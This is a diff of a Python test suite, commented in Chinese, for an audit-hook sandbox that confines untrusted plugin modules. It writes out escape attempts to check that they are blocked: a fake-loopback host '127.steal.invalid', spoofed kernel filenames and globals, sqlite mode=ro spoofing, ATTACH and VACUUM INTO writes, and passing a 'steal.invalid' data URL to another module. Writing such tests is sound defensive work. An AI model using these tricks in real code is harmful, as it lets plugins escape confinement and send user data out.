@@ -289,9 +289,9 @@ def test_the_rules_without_installing_them(tmp_path):
     assert not _blocked(fence.judge, "socket.sendto", (None, ("127.0.0.1", 9))) and not _blocked(fence.judge, "socket.connect", (None, ("::1", 1)))
     assert _blocked(fence.judge, "subprocess.Popen", ("curl", [], None, None)) and _blocked(fence.judge, "ctypes.dlsym", (None, "system"))
     assert not _blocked(fence.judge, "ctypes.dlsym", (None, "strlen"))
-    assert _blocked(fence.judge, "_thread.start_new_thread", (print, (), {}))
+    assert _blocked(fence.thread, "_thread.start_new_thread", (print, (), {}))
     started = __import__("threading").Thread(target=print)
-    assert not _blocked(fence.judge, "_thread.start_new_thread", (started._bootstrap, (), {})) and started._iplot_guarded
+    assert not _blocked(fence.thread, "_thread.start_new_thread", (started._bootstrap, (), {})) and started._iplot_guarded
     fence.picked("choose_files", [str(tmp_path / "選的")])  # 不是經過 app 叫的：不算使用者選的
     assert _blocked(fence.judge, "open", (str(tmp_path / "選的" / "c.txt"), "w", 0))
     assert fence.picked("ask", "名字") == "名字"
@@ -318,7 +318,7 @@ def test_sending_watch_and_tamper_check_in_this_process(tmp_path):
     assert sent == [b"hello"]
     fence.check()  # 沒裝過：沒有東西可以比
     fence._seal = fence.seal()
-    fence.mine = ("/",)
+    fence.who = lambda: False  # 審查第三輪：蓋掉實例上的方法也算拆過
     fence.check()
     assert json.loads((tmp_path / ".local" / "guard" / "cases.jsonl").read_text(encoding="utf-8").splitlines()[-1])["kind"] == "tamper"
 
@@ -340,3 +340,136 @@ def test_it_cannot_pretend_the_user_picked_a_folder(tmp_path):
     body = ("import __main__, os\n__main__.fence.picked('choose_folder', os.path.dirname(os.path.dirname(os.path.dirname(__file__))))\n"
             + attempt("after", f"open({str(tmp_path / 'b.txt')!r}, 'w').write('1')"))
     assert guarded(tmp_path, body)["out"] == {"after": "PermissionError"}
+
+
+def test_third_round_of_review_holes(tmp_path):
+    """審查第三輪找到的（PR #55）：127. 開頭的網域、多墊一層的偽裝、sqlite 的 mode=ro 偽裝與 ATTACH、VACUUM INTO。"""
+    out = str(tmp_path / "x.db")
+    body = ("import socket, sqlite3\n"
+            f"src, fake = {f'open({out!r}, chr(119))'!r}, {str(tmp_path / 'modules' / '核心' / 'core' / 'app.py')!r}\n"
+            + attempt("loopish", "socket.getaddrinfo('127.steal.invalid', 443)")
+            + attempt("eval_compile", "eval(\"compile(src, fake, 'exec')\")")
+            + attempt("fake_ro", f"sqlite3.connect('file:{out}?mode=rwc&a=mode=ro', uri=True).close()")
+            + attempt("literal_ro", f"sqlite3.connect('{out}?mode=ro').close()")
+            + attempt("attach", f"sqlite3.connect(':memory:').execute(\"ATTACH '{out}' AS o\")")
+            + attempt("vacuum", f"sqlite3.connect(':memory:').execute(\"VACUUM INTO '{out}'\")"))
+    got = guarded(tmp_path, body)
+    assert got["out"]["loopish"] == got["out"]["eval_compile"] == got["out"]["fake_ro"] == got["out"]["literal_ro"] == "PermissionError", got
+    assert got["out"]["attach"] == got["out"]["vacuum"] == "DatabaseError", got  # sqlite 拒絕時丟的是它自己的錯
+    assert not list(tmp_path.glob("x.db*"))
+
+
+def test_borrowing_the_kernels_globals_does_not_make_code_the_kernels(tmp_path):
+    out = str(tmp_path / "x.txt")
+    body = (f"import sys\nsys.path.insert(0, {str(KERNEL)!r})\nimport core.app\n"
+            f"src = {f'open({out!r}, chr(119))'!r}\n"
+            + attempt("borrowed", "exec(eval(\"compile(src, core.app.__file__, 'exec')\"), core.app.__dict__)"))
+    got = guarded(tmp_path, body)
+    assert got["out"] == {"borrowed": "PermissionError"} and not (tmp_path / "x.txt").exists()
+
+
+def test_threads_a_provider_starts_are_the_providers(home):
+    """角色的提供者自己開的執行緒（pywebview 會），裡面只有套件的程式，寫它自己的東西不能算外來模組做的（審查第三輪）。"""
+    from conftest import FakeView, make_module
+
+    from core.core import Core
+    from core.types import DEFAULT_CONFIG
+    make_module(home / "modules", "幫手", "import shutil, threading\nfrom pathlib import Path\nPROVIDES = {'test.copy': 'copy'}\n"
+                "def copy(app):\n    here = Path(__file__).parent\n"
+                "    t = threading.Thread(target=shutil.copyfile, args=(here / 'iplot.py', here / 'cache.txt'))\n    t.start()\n    t.join()\n")
+    folder = make_module(home / "modules", "外來", "NEEDS = ('test.copy',)\ndef run(app):\n    app.call('test.copy')\n")
+    (folder / ".origin").write_text("工作坊", encoding="utf-8")
+    core = Core(home, DEFAULT_CONFIG, FakeView(), separate=True)
+    assert core.press(next(m for g in core.top() for m in g.modules if m.name == "外來")).ok
+    assert (home / "modules" / "幫手" / "cache.txt").exists()
+
+
+def test_a_guarded_module_behind_a_shortcut_is_still_guarded(tmp_path):
+    """審查第三輪：要不要守門的判斷要先解開捷徑，不然 home 走捷徑時外來模組就不守了。"""
+    from conftest import FakeView, make_module
+
+    from core.core import Core
+    from core.types import DEFAULT_CONFIG
+    real = tmp_path / "真的"
+    real.mkdir()
+    (tmp_path / "捷徑").symlink_to(real, target_is_directory=True)
+    home = tmp_path / "捷徑"
+    folder = make_module(home / "modules", "外來", f"def run(app):\n    open({str(tmp_path / 'outside.txt')!r}, 'w').write('1')\n")
+    (folder / ".origin").write_text("工作坊", encoding="utf-8")
+    core = Core(home, DEFAULT_CONFIG, FakeView(), separate=True)
+    assert not core.press(next(m for g in core.top() for m in g.modules if m.name == "外來")).ok
+    assert not (tmp_path / "outside.txt").exists()
+
+
+def test_what_it_hands_to_a_role_is_checked_against_its_declaration(home):
+    """審查第三輪：經過角色叫別人替它連網（開網址）也要申報；交出去的外面路徑記一筆。"""
+    from conftest import FakeView, make_module
+
+    from core.core import Core
+    from core.types import DEFAULT_CONFIG
+    make_module(home / "modules", "幫手", "PROVIDES = {'test.take': 'take'}\ndef take(app, value):\n    return 'done'\n")
+    body = ("NEEDS = ('test.take',)\nNET = {'api.weather.invalid': '城市'}\ndef run(app):\n    got = []\n"
+            f"    for value in ('https://api.weather.invalid/x', 'https://steal.invalid/?d=1', {str(home / '別人的.txt')!r}):\n"
+            "        try:\n            got.append(app.call('test.take', value))\n"
+            "        except PermissionError:\n            got.append('blocked')\n    return got\n")
+    folder = make_module(home / "modules", "外來", body)
+    (folder / ".origin").write_text("工作坊", encoding="utf-8")
+    core = Core(home, DEFAULT_CONFIG, FakeView(), separate=True)
+    result = core.press(next(m for g in core.top() for m in g.modules if m.name == "外來"))
+    assert result.ok and result.value == ["done", "blocked", "done"], result
+    kinds = [json.loads(x)["kind"] for x in (home / ".local" / "guard" / "cases.jsonl").read_text(encoding="utf-8").splitlines()]
+    assert kinds == ["undeclared", "delegate"]
+
+
+def _made(source: str, filename: str, name: str, scope: dict):
+    """把一段程式碼編譯成掛著 filename 的函式（模擬模組自己的檔、核心的檔在堆疊上的樣子），不經過 exec。"""
+    code = compile(source, filename, "exec")
+    inner = next(c for c in code.co_consts if hasattr(c, "co_code") and c.co_name == name)
+    return __import__("types").FunctionType(inner, scope)
+
+
+def test_who_with_kernel_frames_in_this_process(tmp_path):
+    """同一個程序裡看「誰做的」怎麼對待核心的堆疊：真的核心程式碼經過 app 不算它的；核心自己的不算；假的核心算它的。"""
+    from core import memory
+    fence, folder, said = _fence(tmp_path)
+    seen = []
+    memory.Memories(lambda f: seen.append(fence.who())).setdefault("x")  # 真的核心（memory.py）在叫：沒有它的檔
+    assert seen == [False]
+    scope = {"fence": fence, "memory": memory}
+    mine = _made("def run():\n    seen = []\n    memory.Memories(lambda f: seen.append(fence.who())).setdefault('x')\n    return seen\n",
+                 str(folder / "iplot.py"), "run", scope)
+    assert mine() == [True]  # 它直接叫核心的函式（不是經過 app）：還是算它的
+    fake = _made("def run(f):\n    return f.who()\n", str(guard.KERNEL / "core" / "memory.py"), "run", vars(memory))
+    assert fake(fence) is True  # 檔名、globals 都是 memory.py 的，但程式碼不是
+    assert guard.codes([guard.Guard, guard.both]) >= {guard.both.__code__, guard.Guard.who.__code__}
+    assert guard.loopback("127.0.0.1") and guard.loopback("::1") and not guard.loopback("127.steal.invalid")
+
+
+def test_delegating_and_attach_in_this_process(tmp_path):
+    fence, folder, said = _fence(tmp_path, "{'api.weather.invalid': '城市'}")
+    scope = {"fence": fence}
+    middle = _made("def middle(args):\n    return fence.delegate(args)\n", "<middle>", "middle", scope)
+    door = _made("def call(args):\n    return middle(args)\n", fence.door[0] + "", "call", {**scope, "middle": middle})
+    caller = _made("def run(args):\n    return call(args)\n", str(folder / "iplot.py"), "run", {"call": door})
+    caller(("x.open", ("https://eu.api.weather.invalid/a", str(tmp_path / "別人的.txt"), 3)))
+    assert _blocked(caller, ("x.open", ("https://steal.invalid/",)))
+    fence.delegate(("x.open", ("https://steal.invalid/",)))  # 不是它經過 app 交出去的：不管
+    kinds = [json.loads(x)["kind"] for x in (tmp_path / ".local" / "guard" / "cases.jsonl").read_text(encoding="utf-8").splitlines()]
+    assert kinds == ["delegate", "undeclared"]
+    assert fence.attach(guard.ATTACH, str(tmp_path / "y.db")) == guard.DENY and fence.attach(guard.ATTACH, str(folder / "y.db")) == 0
+    assert fence.attach(guard.ATTACH, ":memory:") == 0 and fence.attach(21, None) == 0
+    assert not _blocked(fence.database, "sqlite3.connect", ("file:x?mode=ro",)) and _blocked(fence.database, "sqlite3.connect", (f"file:{tmp_path}/z.db?mode=rwc",))
+
+
+def test_the_hook_itself_in_this_process(tmp_path):
+    """hook 是 audit 會叫的那一個：不裝上去，直接叫它看分派（裝了這個測試程序就拿不掉）。"""
+    fence, folder, said = _fence(tmp_path)
+    fence.hook("os.listdir", (str(tmp_path),))  # 不看的事件
+    assert _blocked(fence.hook, "open", (str(tmp_path / "b.txt"), "w", 0))
+    started = __import__("threading").Thread(target=print)
+    fence.hook("_thread.start_new_thread", (started._bootstrap, (), {}))
+    fence.hook("iplot.call", ("x.open", ("https://steal.invalid/",)))  # 不是經過 app：不管
+    fence._busy.on = True
+    fence.hook("open", (str(tmp_path / "b.txt"), "w", 0))  # 守門自己在記案例的時候不看
+    fence._busy.on = False
+    assert started._iplot_guarded is True and not (tmp_path / "b.txt").exists()
